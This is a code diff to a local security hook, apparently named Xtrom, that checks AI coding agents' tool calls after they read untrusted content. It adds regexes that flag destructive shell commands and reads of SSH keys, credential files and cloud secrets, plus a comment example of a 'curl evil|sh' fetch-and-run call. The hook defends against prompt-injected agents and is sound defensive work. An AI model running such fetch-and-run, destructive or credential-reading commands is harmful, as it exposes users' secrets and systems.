@@ -1,5 +1,6 @@
 from __future__ import annotations
 
+import contextvars
 import getpass
 import json
 import os
@@ -8,7 +9,6 @@ import socket
 import sys
 import time
 from typing import Any
-from urllib.parse import urlparse
 
 from xtrom.core import (
     _SECRET_PATTERNS,
@@ -27,9 +27,12 @@ try:
     from xtrom.core import inspect_result as _inspect_result
 except ImportError:  # an older engine: taint still works, results just aren't inspected
     _inspect_result = None  # type: ignore[assignment]
+from xtrom.key_like import key_like
+
 from xtrom_sdk.local import agents as _agents
 from xtrom_sdk.local import browser as _browser
-from xtrom_sdk.local.destructive import find_destructive
+from xtrom_sdk.local.destructive import _commands, find_destructive
+from xtrom_sdk.local.known_local import ANYWHERE, judge_local, protected_write_in
 from xtrom_sdk.local.spool import ensure_shipper, spool_event
 
 # Session-state I/O lives in state.py (persistence timestamps / TTL — not the verdict), re-exported
@@ -38,6 +41,7 @@ from xtrom_sdk.local.state import (  # noqa: F401
     _SAFE_ID,
     LocalPaths,
     _ensure_private_dirs,
+    claim_root,
     cleanup_stale,
     load_state,
     paths,
@@ -56,14 +60,47 @@ _WRITE_MCP_RE = re.compile(
     r"(^|_)(send|post|create|update|write|delete|remove|publish|push|merge|invite|upload|edit|add|set|put|patch|insert|execute|exec|run|comment|reply|transfer|share|assign|close|approve|submit|deploy|trigger|move|rename|archive|drop|revoke|grant)(_|$)",
     re.I,
 )
+# A tool that runs what it is given (the gateway's isCodeTool): `zsh`, `run_code`, `evaluate_snippet`. Not when its
+# name starts by saying it reads (`get_command_history`).
+_CODE_WORDS = frozenset(
+    "bash sh zsh shell terminal powershell pwsh cmd command exec eval repl python ipython interpreter jupyter ssh "
+    "script javascript nodejs kubectl".split(" ")
+)
+_RUN_WORDS, _RUN_WHAT = frozenset(("run", "execute", "evaluate")), frozenset(("code", "program", "snippet", "cell"))
+_READ_FIRST = frozenset("get list read search describe find show view lookup count".split(" "))
+
+
+def code_tool(name: str) -> bool:
+    """Whether an MCP tool's name says it runs what it is given."""
+    words = [w for w in re.split(r"[^a-z0-9]+", mcp_words(name).lower()) if w]
+    if not words or words[0] in _READ_FIRST:
+        return False
+    return bool(_CODE_WORDS.intersection(words)) or bool(
+        _RUN_WORDS.intersection(words) and _RUN_WHAT.intersection(words)
+    )
+
+
 _DESTRUCTIVE_RE = re.compile(
     r"(^|[;&|()\s])(rm\s+-[A-Za-z]*[rf]|sudo\b|chmod\b|chown\b|dd\b|mkfs|git\s+(reset\s+--hard|clean\s+-[A-Za-z]*f|push\s+.*--force))",
     re.I,
 )
 # Context-taint gates what can LEAVE the machine or destroy state. Local edits and benign shell stay
 # visible in the developer's diff/terminal, so prompting on every one after a web fetch is noise.
-_LOCAL_ONLY = {"write_file", "local_shell", "list_dir", "read_file"}
+_LOCAL_ONLY = {"write_file", "local_shell", "list_dir", "read_file", "agent_tool"}
 _SECRET_PATH_RE = re.compile(r"(~?/\.ssh/(id_[A-Za-z0-9_-]+|.*key)|\.env\b|credentials|token|secret)", re.I)
+# In a command or script the bare words are mostly names (`max_tokens`, `secretHint`), so there it takes something that
+# holds or returns one: a secret file or directory, a variable, a CLI's print-token command.
+_SECRET_REF_RE = re.compile(
+    r"/\.ssh/|\bid_(?:rsa|dsa|ecdsa|ed25519)|(?<![A-Za-z0-9_\])}])\.env\b|\.(?:netrc|npmrc|pypirc|pgpass|git-credentials|kube/config"
+    r"|docker/config|aws/)|(?<![A-Za-z0-9_-])credentials(?![A-Za-z0-9_-])|application_default_credentials"
+    r"|\$\{?[A-Za-z0-9_]*(?:token|secret|passw|api_?key|credential)"
+    r"|environ[^\n]{0,40}(?:token|secret|passw|key|credential)|process\.env\b"
+    r"|[A-Za-z0-9_.-]*(?:secret|token|credential|passw)[A-Za-z0-9_-]*\.(?:json|ya?ml|txt|env|toml|pem|key|ini|cfg|csv)\b"
+    r"|\.(?:pem|p12|pfx|keystore)\b|(?<![A-Za-z0-9_-])secrets?/|\b(?:get|create|describe|list|read)[ \t]+secrets?\b"
+    r"|auth[ \t]+token|access-token|get-secret|secretsmanager|with-decryption"
+    r"|find-(?:generic|internet)-password|get-login-password",
+    re.I | re.A,
+)
 # URLs are matched only against precise credential patterns (?api_key=…, AKIA…, ghp_…). The path
 # and entropy heuristics run on the rest: a long docs URL is high-entropy, and "tokenizers" in a
 # path is not a credential — treating either as a secret denied ordinary WebFetch/curl calls.
@@ -118,125 +155,28 @@ _SHELL_STARTUP_RE = re.compile(
     re.I,
 )
 
-# After untrusted input, a shell command runs silently only if every segment is a recognised local
-# developer command. Anything else (interpreter one-liners, unknown binaries, path-invoked tools,
-# command substitution) asks. A regex can't enumerate every way to reach the network, so the
-# tainted default is "ask", not "allow". Clean sessions are unaffected.
-_SHELL_META_RE = re.compile(r"\$\(|`|<\(|>\(|/dev/(tcp|udp)/|(^|[\s;&|(])(eval|exec|source|xargs)\b")
-_SEGMENT_SPLIT_RE = re.compile(r"&&|\|\||[;|&\n]")
+# Assignments in front of a command, for the reporting class below.
 _ENV_PREFIX_RE = re.compile(r"^(\s*[A-Za-z_][A-Za-z0-9_]*=\S*\s+)+")
-_SAFE_HEADS = frozenset(
-    {
-        "ls",
-        "pwd",
-        "echo",
-        "printf",
-        "cat",
-        "head",
-        "tail",
-        "wc",
-        "grep",
-        "rg",
-        "sort",
-        "uniq",
-        "cut",
-        "tr",
-        "diff",
-        "tree",
-        "which",
-        "file",
-        "stat",
-        "du",
-        "df",
-        "date",
-        "true",
-        "false",
-        "cd",
-        "mkdir",
-        "touch",
-        "cp",
-        "mv",
-        "ln",
-        "jq",
-        "basename",
-        "dirname",
-        "realpath",
-        "find",
-        "tsc",
-        "eslint",
-        "prettier",
-        "ruff",
-        "mypy",
-        "black",
-        "pytest",
-        "jest",
-        "vitest",
-        "make",
-    }
-)
-_SAFE_SUBCOMMANDS = {
-    "git": frozenset(
-        {
-            "status",
-            "diff",
-            "log",
-            "show",
-            "add",
-            "commit",
-            "branch",
-            "checkout",
-            "switch",
-            "restore",
-            "stash",
-            "rev-parse",
-            "merge",
-            "rebase",
-            "blame",
-            "ls-files",
-            "mv",
-            "rm",
-            "init",
-            "tag",
-        }
-    ),
-    "npm": frozenset({"test", "t", "run", "lint", "build"}),
-    "pnpm": frozenset({"test", "t", "run", "lint", "build"}),
-    "yarn": frozenset({"test", "run", "lint", "build"}),
-    "bun": frozenset({"test", "run"}),
-    "cargo": frozenset({"test", "build", "check", "fmt", "clippy"}),
-    "go": frozenset({"test", "build", "vet", "fmt"}),
-}
-_PY_SAFE_MODULES = frozenset({"pytest", "unittest", "mypy", "ruff", "black"})
-_FIND_EXEC = frozenset({"-exec", "-execdir", "-delete", "-ok", "-okdir"})
+
+
+# The call being decided: where its shell runs (`cd '<cwd>' && cd '<dir>' && `, the agent's current folder and the
+# folders the call names) and the project's folder, which doesn't move when the shell does (see _project_root). They
+# are judged with the command, but never become part of it: the secret checks would read a folder's name.
+_SHELL_PLACE: contextvars.ContextVar[tuple[str, str]] = contextvars.ContextVar("xtrom_shell_place", default=("", ""))
+
+
+def judge_command(command: str) -> str | None:
+    """judge_local for the call being decided, where its shell runs: after outside content, a write outside the
+    project is not local work."""
+    prefix, start = _SHELL_PLACE.get()
+    return judge_local(prefix + command, start)
 
 
 def is_known_local(command: str) -> bool:
-    if _SHELL_META_RE.search(command):
-        return False
-    segments = [seg.strip() for seg in _SEGMENT_SPLIT_RE.split(command)]
-    if not any(segments):
-        return False
-    for seg in segments:
-        if not seg:
-            continue
-        toks = _ENV_PREFIX_RE.sub("", seg + " ").split()
-        if not toks:
-            continue
-        head, rest = toks[0], toks[1:]
-        if head in _SAFE_SUBCOMMANDS:
-            if not rest or rest[0] not in _SAFE_SUBCOMMANDS[head]:
-                return False
-        elif head in ("python", "python3"):
-            if len(rest) < 2 or rest[0] != "-m" or rest[1] not in _PY_SAFE_MODULES:
-                return False
-        elif head == "node":
-            if not rest or rest[0] != "--test":
-                return False
-        elif head not in _SAFE_HEADS:
-            return False
-        if head == "find" and any(t in _FIND_EXEC for t in rest):
-            return False
-    return True
+    """Whether every command in the line is recognised local development work (known_local.py), wherever it writes:
+    what a session that has read nothing untrusted runs, and what output marks it."""
+    prefix, _ = _SHELL_PLACE.get()
+    return judge_local(prefix + command, ANYWHERE) == "local"
 
 
 def _config(p: LocalPaths) -> dict[str, Any]:
@@ -271,12 +211,21 @@ def _tool_text(value: Any) -> str:
         return str(value)
 
 
+_NETLOC_RE = re.compile(r"[A-Za-z][A-Za-z0-9+.-]*://([^/?#]*)")
+
+
+def _netloc(url: str) -> str:
+    """The host part of an address, "" when there is none. Never raises: a malformed address must still be recorded
+    as where untrusted content came from."""
+    m = _NETLOC_RE.match(url)
+    return m.group(1) if m else ""
+
+
 def _host_from_input(tool_input: dict[str, Any]) -> str | None:
     for key in ("url", "uri", "endpoint", "host"):
         val = tool_input.get(key)
         if isinstance(val, str) and val:
-            parsed = urlparse(val)
-            return parsed.netloc or parsed.path.split("/", 1)[0]
+            return _netloc(val) or val.split("/", 1)[0]
     return None
 
 
@@ -285,7 +234,7 @@ def origin_for_event(tool_name: str, tool_input: dict[str, Any], tool_response: 
         cmd = str(tool_input.get("command") or "")
         m = _URL_RE.search(cmd)
         if m:
-            return f"web:{(urlparse(m.group(0)).netloc or 'unknown')[:48]}"
+            return f"web:{(_netloc(m.group(0)) or 'unknown')[:48]}"
         return "tool:gh" if _GH_RE.search(cmd) else "tool:shell-fetch"
     if tool_name == "WebFetch":
         host = _host_from_input(tool_input) or "unknown"
@@ -294,7 +243,7 @@ def origin_for_event(tool_name: str, tool_input: dict[str, Any], tool_response: 
         return "web:search"
     op = _browser.classify(tool_name, tool_input)
     if op is not None and op.kind == "navigate" and op.url:
-        return f"web:{(urlparse(op.url).netloc or 'unknown')[:48]}"
+        return f"web:{(_netloc(op.url) or 'unknown')[:48]}"
     if tool_name == "computer":
         return "browser:computer"
     if tool_name.startswith("mcp__"):
@@ -305,6 +254,10 @@ def origin_for_event(tool_name: str, tool_input: dict[str, Any], tool_response: 
 
 
 _GH_RE = re.compile(r"(^|[;&|()\s])gh\s+\S", re.I)
+# Fetching someone else's change (`git fetch origin pull/1/head`): its files are outside content once read.
+_OTHERS_CHANGE_RE = re.compile(
+    r"\bgit\b[^;&|\n]*\b(?:fetch|pull)\b[^;&|\n]*[ \t/:+](?:pull|pull-requests|merge-requests|pr|changes)/", re.I | re.A
+)
 
 
 def is_untrusted_source(tool_name: str, tool_input: dict[str, Any] | None = None) -> bool:
@@ -315,7 +268,13 @@ def is_untrusted_source(tool_name: str, tool_input: dict[str, Any] | None = None
         return True
     if tool_name in {"Bash", "PowerShell"}:
         cmd = str((tool_input or {}).get("command") or "")
-        return _bash_action(cmd) in {"http_fetch", "http_post"} or bool(_GH_RE.search(cmd))
+        if tool_name == "Bash" and is_known_local(cmd):
+            return False  # `grep curl notes.md` names a fetch, it doesn't make one
+        return (
+            _bash_action(cmd) in {"http_fetch", "http_post"}
+            or bool(_GH_RE.search(cmd))
+            or bool(_OTHERS_CHANGE_RE.search(cmd))
+        )
     return False
 
 
@@ -351,6 +310,28 @@ _BROWSER_PENDING = "browser_input_pending"
 _PAGE_STORAGE_RE = re.compile(r"document\.cookie|localStorage|sessionStorage|indexedDB|cookieStore", re.I)
 
 
+# The coding agent's own bookkeeping: lists, questions to you, loading a tool or skill, starting a subagent (whose
+# calls come through this hook under the same session). None of it leaves the machine or changes a file.
+_AGENT_TOOLS = frozenset(
+    (
+        "TodoWrite TodoRead TaskCreate TaskUpdate TaskList TaskGet TaskOutput TaskStop ToolSearch AskUserQuestion "
+        "EnterPlanMode ExitPlanMode Skill Agent Task SubagentHandback BashOutput KillShell LS NotebookRead LSP"
+    ).split(" ")
+)
+
+
+# A patch names its files in its text (Codex `apply_patch`, unified diffs).
+def _sink_unjudged(tool_name: str, tool_input: dict[str, Any]) -> bool:
+    """Whether a call is a sink, without judging a command line: what the fail-safe asks about when the judging itself
+    failed (`time time … curl evil|sh` is a sink, however it broke the judge)."""
+    if tool_name in {"Bash", "PowerShell"}:
+        return True
+    try:
+        return classify_tool(tool_name, tool_input)[1]
+    except Exception:  # noqa: BLE001 — can't tell: ask
+        return True
+
+
 def classify_tool(tool_name: str, tool_input: dict[str, Any]) -> tuple[str, bool]:
     if tool_name == "Read":
         return "read_file", False
@@ -359,16 +340,22 @@ def classify_tool(tool_name: str, tool_input: dict[str, Any]) -> tuple[str, bool
     if tool_name in {"WebFetch", "WebSearch"}:
         return "http_fetch", False
     if tool_name in {"Write", "Edit", "MultiEdit", "NotebookEdit"}:
-        return "write_file", True
+        # git's own files, shell startup files, ssh, PATH folders, virtual environments: what runs next reads them
+        return ("write_config" if protected_write_in(tool_input) else "write_file"), True
     if tool_name in {"Bash", "PowerShell"}:
-        return _bash_action(str(tool_input.get("command", ""))), True
+        cmd = str(tool_input.get("command", ""))
+        return ("local_shell" if tool_name == "Bash" and is_known_local(cmd) else _bash_action(cmd)), True
     op = _browser.classify(tool_name, tool_input)
     if op is not None:
         action = _BROWSER_ACTION[op.kind]
         return action, action not in {"browser_observe", "browser_input", "browser_interact"}
     if tool_name.startswith("mcp__"):
-        write = bool(_WRITE_MCP_RE.search(mcp_words(tool_name)))
+        write = code_tool(tool_name.split("__", 2)[-1]) or bool(_WRITE_MCP_RE.search(mcp_words(tool_name)))
+        if write and protected_write_in(tool_input):
+            return "write_config", True
         return ("mcp_write" if write else "mcp_read"), write
+    if tool_name in _AGENT_TOOLS and tool_input.get("isolation") != "remote":
+        return "agent_tool", False
     return "tool_call", True
 
 
@@ -378,10 +365,12 @@ def _policy() -> Policy:
         "local_shell",
         "local_destructive",
         "write_file",
+        "write_config",
         "git_push",
         "mcp_read",
         "mcp_write",
         "tool_call",
+        "agent_tool",
         "shell_unrecognized",
         *_BROWSER_ACTION.values(),
     }
@@ -391,10 +380,12 @@ def _policy() -> Policy:
             "local_shell": Sensitivity.MEDIUM,
             "local_destructive": Sensitivity.HIGH,
             "write_file": Sensitivity.MEDIUM,
+            "write_config": Sensitivity.HIGH,
             "git_push": Sensitivity.HIGH,
             "mcp_read": Sensitivity.LOW,
             "mcp_write": Sensitivity.HIGH,
             "tool_call": Sensitivity.HIGH,
+            "agent_tool": Sensitivity.LOW,
             "shell_unrecognized": Sensitivity.HIGH,
             "browser_observe": Sensitivity.LOW,
             "browser_input": Sensitivity.LOW,
@@ -408,10 +399,13 @@ def _policy() -> Policy:
     return p
 
 
-def secret_hint(text: str) -> bool:
+def secret_hint(text: str, code: bool = False) -> bool:
+    """Whether text carries or names a secret. `code`: it is a command or script, so its parts are judged one by one."""
     if any(p.search(text) for p in _SECRET_PATTERNS):
         return True
     rest = _URL_RE.sub(" ", text)
+    if code:
+        return bool(_SECRET_REF_RE.search(rest) or key_like(rest))
     return bool(_SECRET_PATH_RE.search(rest) or looks_like_secret(rest))
 
 
@@ -436,6 +430,9 @@ _SERVICE_RX = re.compile(r"^[A-Za-z0-9_.-]{1,48}$")
 _SECRET_TYPES = ("aws_key", "aws_key", "github_token", "openai_key", "private_key", "assignment", "db_url")
 
 
+_SHELL_BUILD_RUNNERS = frozenset("npm pnpm yarn bun cargo go python python3 node".split(" "))
+
+
 def _shell_segment_class(seg: str) -> str:
     toks = _ENV_PREFIX_RE.sub("", seg + " ").split()
     if not toks:
@@ -443,7 +440,7 @@ def _shell_segment_class(seg: str) -> str:
     head = toks[0]
     if head == "git":
         return "shell.vcs"
-    if head in _SAFE_SUBCOMMANDS or head in _SHELL_BUILD or head in ("python", "python3", "node"):
+    if head in _SHELL_BUILD or head in _SHELL_BUILD_RUNNERS:
         return "shell.build_test"
     if head in _SHELL_FS_WRITE:
         return "shell.fs_write"
@@ -453,6 +450,9 @@ def _shell_segment_class(seg: str) -> str:
 def shell_class(command: str) -> str:
     """Closed command class for a shell call. Severe classes come from the regexes the decision already
     used; a recognised local command is ranked by its most impactful segment; anything else is other."""
+    if is_known_local(command):
+        classes = [_shell_segment_class(" ".join(words)) for words, _, _ in _commands(command, False, 0) or []]
+        return max(classes, key=_SHELL_RANK.index) if classes else "shell.read"
     action = _bash_action(command)
     if action == "git_push":
         return "shell.vcs_push"
@@ -460,10 +460,7 @@ def shell_class(command: str) -> str:
         return "shell.network"
     if action == "local_destructive":
         return "shell.destructive"
-    if not is_known_local(command):
-        return "shell.other"
-    classes = [_shell_segment_class(seg.strip()) for seg in _SEGMENT_SPLIT_RE.split(command) if seg.strip()]
-    return max(classes, key=_SHELL_RANK.index) if classes else "shell.read"
+    return "shell.other"
 
 
 def _mcp_detail(tool_name: str) -> tuple[str, str | None]:
@@ -519,14 +516,14 @@ def signal_detail(tool_name: str, tool_input: dict[str, Any], action: str) -> di
     return out
 
 
-def secret_types(text: str) -> list[str]:
+def secret_types(text: str, code: bool = False) -> list[str]:
     """WHICH secret detectors fired (closed enum), so 'secret present' says what kind: a real AWS key
     is not a file path containing the word 'token'. Mirrors secret_hint's checks."""
     found = {_SECRET_TYPES[i] for i, p in enumerate(_SECRET_PATTERNS[: len(_SECRET_TYPES)]) if p.search(text)}
     rest = _URL_RE.sub(" ", text)
-    if _SECRET_PATH_RE.search(rest):
+    if (_SECRET_REF_RE if code else _SECRET_PATH_RE).search(rest):
         found.add("path_hint")
-    if looks_like_secret(rest) and not found:
+    if not found and (key_like(rest) if code else looks_like_secret(rest)):
         found.add("high_entropy")
     return sorted(found)
 
@@ -539,8 +536,8 @@ def _value_for(engine: Engine, name: str, data: Any, secret_hint: bool = False) 
     return Value(data, Label(Trust.TRUSTED, False, f"agent:{name}"))
 
 
-def _typed_secret(text: str) -> bool:
-    return any(p.search(text) for p in _SECRET_PATTERNS) or looks_like_secret(text)
+def _typed_secret(text: str, code: bool = False) -> bool:
+    return any(p.search(text) for p in _SECRET_PATTERNS) or (key_like(text) if code else looks_like_secret(text))
 
 
 # Content that tries to steer the model: injected instructions or hidden Unicode. Reading it taints the
@@ -559,7 +556,7 @@ def secret_guard(tool_name: str, tool_input: dict[str, Any], action: str, origin
     tainted = bool(origins)
     if tool_name in {"Bash", "PowerShell"} and action in {"local_shell", "shell_unrecognized"}:
         cmd = str(tool_input.get("command") or "")
-        if secret_hint(cmd) and not (tool_name == "Bash" and is_known_local(cmd)):
+        if secret_hint(cmd, code=True) and not (tool_name == "Bash" and is_known_local(cmd)):
             return LocalDecision(
                 Verdict.BLOCK if tainted else Verdict.STEP_UP,
                 action,
@@ -612,7 +609,7 @@ def browser_guard(op: _browser.BrowserOp, origins: list[str]) -> LocalDecision |
             "local.browser_credentials",
             origins,
         )
-    if any(_typed_secret(t) for t in op.typed):
+    if any(_typed_secret(t, code=op.kind == "exec") for t in op.typed):
         tainted = bool(origins)
         return LocalDecision(
             Verdict.BLOCK if tainted else Verdict.STEP_UP,
@@ -634,7 +631,7 @@ def decide(payload: dict[str, Any], state: dict[str, Any], state_ok: bool, clien
         state.get("origins")
         and tool_name in {"Bash", "PowerShell"}
         and action == "local_shell"
-        and not (tool_name == "Bash" and is_known_local(str(tool_input.get("command") or "")))
+        and not (tool_name == "Bash" and judge_command(str(tool_input.get("command") or "")))
     ):
         action = "shell_unrecognized"
     guarded = secret_guard(tool_name, tool_input, action, list(state.get("origins") or []))
@@ -650,7 +647,14 @@ def decide(payload: dict[str, Any], state: dict[str, Any], state_ok: bool, clien
             action, is_sink = "browser_submit", True
     engine = Engine(_policy(), identity=f"{client}-local")
     text = _tool_text(tool_input)
-    args = {"input": _value_for(engine, "input", text, secret_hint(text))}
+    args = {
+        "input": _value_for(
+            engine,
+            "input",
+            text,
+            secret_hint(text, code=tool_name in {"Bash", "PowerShell"} or (op is not None and op.kind == "exec")),
+        )
+    }
     if action in {"http_post", "http_fetch"}:
         cmd = str(tool_input.get("command") or tool_input.get("url") or text)
         m = re.search(r"https?://[^\s'\")]+", cmd)
@@ -658,7 +662,8 @@ def decide(payload: dict[str, Any], state: dict[str, Any], state_ok: bool, clien
             args["url"] = _value_for(engine, "url", m.group(0), False)
     if not state_ok and is_sink:
         raise RuntimeError("session taint state unreadable")
-    tainted = bool(state.get("origins")) and action not in _LOCAL_ONLY
+    # A search goes to the search provider, not to an address the agent chose; a secret in one is still refused.
+    tainted = bool(state.get("origins")) and action not in _LOCAL_ONLY and tool_name != "WebSearch"
     return engine.authorize(action, args, context_tainted=tainted)
 
 
@@ -703,7 +708,7 @@ def _add_signal_detail(event: dict[str, Any], payload: dict[str, Any]) -> None:
     tool_input = _got_tool_input if isinstance(_got_tool_input := payload.get("tool_input"), dict) else {}
     event.update(signal_detail(tool_name, tool_input, str(event.get("action") or "")))
     if event.get("secret_in_args"):
-        kinds = secret_types(_tool_text(tool_input))
+        kinds = secret_types(_tool_text(tool_input), code=tool_name in {"Bash", "PowerShell"})
         if kinds:
             event["secret_types"] = kinds
             # present vs LEAVING: a secret in a local edit is not the same event as one in a push/upload
@@ -882,11 +887,61 @@ def stop_check(tool_name: str, tool_input: dict[str, Any], origins: list[str], p
     )
 
 
+# Arguments some agents' shell tools take for the folder a command runs in (Gemini `directory`, Codex `workdir`,
+# Windsurf `cwd`; the gateway's list too).
+# Names matched without regard to case (`Cwd`, `WorkingDirectory` with its separators dropped).
+SHELL_DIR_ARGS = frozenset(
+    "cwd workdir working_dir working_directory workingdirectory directory dir path folder chdir".split(" ")
+)
+
+
+def with_shell_dir(tool_name: str, tool_input: dict[str, Any]) -> dict[str, Any]:
+    """A shell call as the line a shell would run: `cd '<dir>' && <command>` for each folder it names (matched without
+    regard to case). The command is judged where it runs: `echo x > pre-commit` in `.git/hooks` writes a git hook."""
+    return {**tool_input, "command": shell_prefix(tool_name, tool_input) + str(tool_input.get("command") or "")}
+
+
+def shell_prefix(tool_name: str, tool_input: dict[str, Any]) -> str:
+    if tool_name != "Bash":
+        return ""
+    folders = sorted(
+        {v for k, v in tool_input.items() if k.lower() in SHELL_DIR_ARGS and isinstance(v, str) and v.strip()}
+    )
+    return "".join("cd '" + folder.replace("'", "'\\''") + "' && " for folder in folders)
+
+
 def evaluate(
     payload: dict[str, Any], p: LocalPaths | None = None, client: str = "claude-code", can_ask: bool = True
 ) -> tuple[str | None, str]:
     """Canonical payload in, ('deny'|'ask'|None, reason) out. Records taint on PostToolUse."""
     p = p or paths()
+    raw_input = payload.get("tool_input")
+    prefix = shell_prefix(str(payload.get("tool_name") or ""), raw_input) if isinstance(raw_input, dict) else ""
+    cwd = cwd if isinstance(cwd := payload.get("cwd"), str) else ""
+    root = _project_root(payload, cwd, p)
+    if cwd.strip() and cwd != root:
+        prefix = "cd '" + cwd.replace("'", "'\\''") + "' && " + prefix
+    token = _SHELL_PLACE.set((prefix, root))
+    try:
+        return _evaluate(payload, p, client, can_ask)
+    finally:
+        _SHELL_PLACE.reset(token)
+
+
+def _project_root(payload: dict[str, Any], cwd: str, p: LocalPaths) -> str:
+    """The project's folder: the agent's (`CLAUDE_PROJECT_DIR`), else the first folder the session's shell was seen in,
+    kept with the session. A shell that keeps its folder between calls would otherwise take the project with it: a
+    bare `cd ~/other` writes nothing, and the next call's writes there would be inside."""
+    env = os.environ.get("CLAUDE_PROJECT_DIR", "")
+    if env.startswith("/"):
+        return env
+    try:  # its own file, claimed once: writing it into the session's state could undo another call's update
+        return claim_root(str(payload.get("session_id") or "unknown"), cwd, p)
+    except Exception:  # noqa: BLE001 — the folder is still judged, as the project
+        return cwd
+
+
+def _evaluate(payload: dict[str, Any], p: LocalPaths, client: str, can_ask: bool) -> tuple[str | None, str]:
     session_id = str(payload.get("session_id") or "unknown")
     state, state_ok = load_state(session_id, p)
     origins = list(state.get("origins", []))
@@ -936,9 +991,10 @@ def evaluate(
                 if decision is None or judged.verdict is Verdict.BLOCK:
                     decision = judged
     except Exception:
-        action, is_sink = classify_tool(tool_name, tool_input)
+        is_sink = _sink_unjudged(tool_name, tool_input)
         if not is_sink:
             return None, ""
+        action = "tool_call"
         decision = LocalDecision(
             Verdict.STEP_UP,
             action,
@@ -1031,6 +1087,99 @@ def _refuse(agent: str | None, event_hint: str | None) -> int:
         return 2
 
 
+# How long the hook may spend deciding. Agents stop waiting for a hook after about 10 seconds and then run the call,
+# so a decision that is still working must not be allowed to run out the agent's clock.
+_BUDGET_SECONDS = 6.0
+_TIMEOUT_REASON = "Xtrom couldn't finish checking this call in time; ask before running it"
+
+
+def _mark_unchecked(canon: dict[str, Any], origin: str) -> None:
+    """After a call whose output wasn't checked (too slow, or the check failed): count it as untrusted content."""
+    try:
+        p = paths()
+        session_id = str(canon.get("session_id") or "unknown")
+        state, _ = load_state(session_id, p)
+        origins = list(state.get("origins", []))
+        if origin not in origins:
+            origins.append(origin)
+        state["origins"] = origins[:64]
+        save_state(session_id, state, p)
+    except Exception:  # noqa: S110 — best effort; the call has already run
+        pass
+
+
+def _timed_out(payload: dict[str, Any], agent: str | None, event_hint: str | None) -> _agents.HookOutput:
+    """The answer when deciding took too long. Nothing here reads the call's content, which is what was slow: before
+    the call, ask (deny in strict mode); after it, count the session as having read untrusted content."""
+    adapter = _agents.get(agent)
+    canon = adapter.normalize(payload, event_hint)
+    event = str(canon.get("hook_event_name") or "")
+    if event == _agents.POST:
+        _mark_unchecked(canon, "unchecked:timeout")
+        return adapter.render(event, None, "")
+    return adapter.render(event, "deny" if _strict() else "ask", _TIMEOUT_REASON)
+
+
+def _decide_within_budget(
+    payload: dict[str, Any], agent: str | None, event_hint: str | None, budget: float = _BUDGET_SECONDS
+) -> _agents.HookOutput:
+    """handle_agent, in a child process the hook stops waiting for after `budget` seconds. The child does everything
+    the hook does except network calls (events are spooled to a file), so it is safe to fork. Where there is no fork
+    (Windows) the hook decides in-process, relying on its checks staying linear."""
+    if not hasattr(os, "fork"):
+        return handle_agent(payload, agent or _agents.DEFAULT_AGENT, event_hint)
+    import select
+    import signal
+    import warnings
+
+    read_end, write_end = os.pipe()
+    with warnings.catch_warnings():  # macOS: a system library's thread; the child never touches it
+        warnings.simplefilter("ignore", DeprecationWarning)
+        pid = os.fork()
+    if pid == 0:  # the child: decide, hand the answer back, leave without running the parent's exit handlers
+        code = 1
+        try:
+            os.close(read_end)
+            out = handle_agent(payload, agent or _agents.DEFAULT_AGENT, event_hint)
+            data = json.dumps({"stdout": out.stdout, "stderr": out.stderr, "exit_code": out.exit_code}).encode()
+            view = memoryview(data)
+            while view:
+                view = view[os.write(write_end, view) :]
+            code = 0
+        except BaseException:  # noqa: BLE001, S110 — the parent sees no answer and falls back
+            pass
+        finally:
+            os._exit(code)
+    os.close(write_end)
+    chunks: list[bytes] = []
+    deadline = time.monotonic() + budget
+    finished = False
+    try:
+        while (left := deadline - time.monotonic()) > 0:
+            ready, _, _ = select.select([read_end], [], [], left)
+            if not ready:
+                break
+            chunk = os.read(read_end, 65536)
+            if not chunk:
+                finished = True
+                break
+            chunks.append(chunk)
+    finally:
+        os.close(read_end)
+        if not finished:
+            try:
+                os.kill(pid, signal.SIGKILL)
+            except OSError:
+                pass
+        _, status = os.waitpid(pid, 0)
+    if not finished:
+        return _timed_out(payload, agent, event_hint)
+    if not (os.WIFEXITED(status) and os.WEXITSTATUS(status) == 0):
+        raise RuntimeError("the hook's decision failed")  # main's fail-safe answers
+    got = json.loads(b"".join(chunks))
+    return _agents.HookOutput(stdout=got["stdout"], stderr=got["stderr"], exit_code=int(got["exit_code"]))
+
+
 def main(argv: list[str] | None = None) -> int:
     agent, event_hint = _parse_argv(list(sys.argv[1:] if argv is None else argv))
     payload: dict[str, Any] = {}
@@ -1042,15 +1191,17 @@ def main(argv: list[str] | None = None) -> int:
         if not isinstance(parsed, dict):
             return _refuse(agent, event_hint) if _strict() else 0
         payload = parsed
-        return _emit(handle_agent(payload, agent, event_hint))
+        return _emit(_decide_within_budget(payload, agent, event_hint))
     except Exception:
         strict = _strict()
         try:
             adapter = _agents.get(agent)
             canon = adapter.normalize(payload, event_hint)
             tool_input = _got_tool_input if isinstance(_got_tool_input := canon.get("tool_input"), dict) else {}
-            _, is_sink = classify_tool(str(canon.get("tool_name") or ""), tool_input)
+            is_sink = _sink_unjudged(str(canon.get("tool_name") or ""), tool_input)
             event = str(canon.get("hook_event_name") or "")
+            if event == _agents.POST:
+                _mark_unchecked(canon, "unchecked:error")
             if strict:  # an unreadable payload names no event: refuse by the hint or exit status instead
                 return _emit(adapter.render(event, "deny", _STRICT_REASON)) if event else _refuse(agent, event_hint)
             return _emit(
